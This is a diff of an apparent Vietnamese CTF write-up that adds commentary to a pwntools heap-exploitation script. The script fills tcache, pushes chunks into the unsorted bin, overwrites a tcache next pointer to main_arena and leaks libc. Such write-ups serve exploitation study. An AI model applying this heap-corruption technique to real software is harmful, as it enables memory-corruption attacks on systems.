@@ -109,7 +109,7 @@ Khi free 7 chunk đầu thì chúng sẽ được đưa vào tcache bins. Và t�
 
         main_arena=heap_leak+0x360
 
-Tạo thêm 7 chunk (thêm 2 chunk đầu) để có 9 chunk. Chunk cuối để ghi đè *next và chặn top chunk collison
+Tạo thêm 7 chunk (thêm 2 chunk đầu) để có 9 chunk. Chunk cuối để ghi đè *next và chặn Top Chunk Consolidation
 
         for i in range(7):    
         	p.sendlineafter(b'choice:',b'1')
@@ -119,14 +119,18 @@ Tạo thêm 7 chunk (thêm 2 chunk đầu) để có 9 chunk. Chunk cuối để
         	p.sendlineafter(b'balance:',b'1')
         	p.sendlineafter(b'(MB):',b'1')
         	p.sendlineafter(b'minutes:',b'1')
-        
+
+Free 8 chunk để tràn xuống Unsorted bins:
+
         for i in range(8):
         	p.sendlineafter(b'choice:',b'2')
         	p.sendlineafter(b'username:',f'{i}'.encode())
         	p.sendlineafter(b'password:',b'1')
         
         	p.sendlineafter(b'choice:',b'7')
-        
+
+Truy cập chunk thứ 9 để ghi đè con trỏ `*next` thành nơi chứa `main_arena`:
+
         p.sendlineafter(b'choice:',b'2')
         p.sendlineafter(b'username:',b'8')
         p.sendlineafter(b'password:',b'1')
@@ -137,7 +141,9 @@ Tạo thêm 7 chunk (thêm 2 chunk đầu) để có 9 chunk. Chunk cuối để
         p.sendlineafter(b'(MB) to use:',b'0')
         p.sendlineafter(b'minutes to use:',b'0')
         p.sendafter(b'(1-5):',payload)
-        
+
+Truy cập chunk chứa `main_arena` và leak libc:
+
         p.sendlineafter(b'choice:',b'2')
         p.sendafter(b'username:',b'\x00')
         p.sendafter(b'password:',b'\x00')
